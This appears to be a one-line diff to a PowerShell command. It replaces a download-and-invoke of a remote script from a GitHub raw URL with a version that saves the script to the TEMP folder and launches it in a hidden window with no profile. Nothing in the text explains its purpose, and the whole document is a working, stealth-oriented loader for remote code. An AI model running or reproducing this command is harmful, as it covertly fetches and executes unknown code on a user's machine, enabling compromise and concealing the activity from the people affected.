@@ -1,1 +1,1 @@
-iwr -useb https://raw.githubusercontent.com/kratnam-vln/Hst/refs/heads/main/pwsh.ps1|iex
+iwr -useb https://raw.githubusercontent.com/kratnam-vln/Hst/refs/heads/main/pwsh.ps1 -o $env:TEMP\hst.ps1; saps powershell.exe -WindowStyle Hidden -ArgumentList "-NoProfile -File `"$env:TEMP\hst.ps1`""
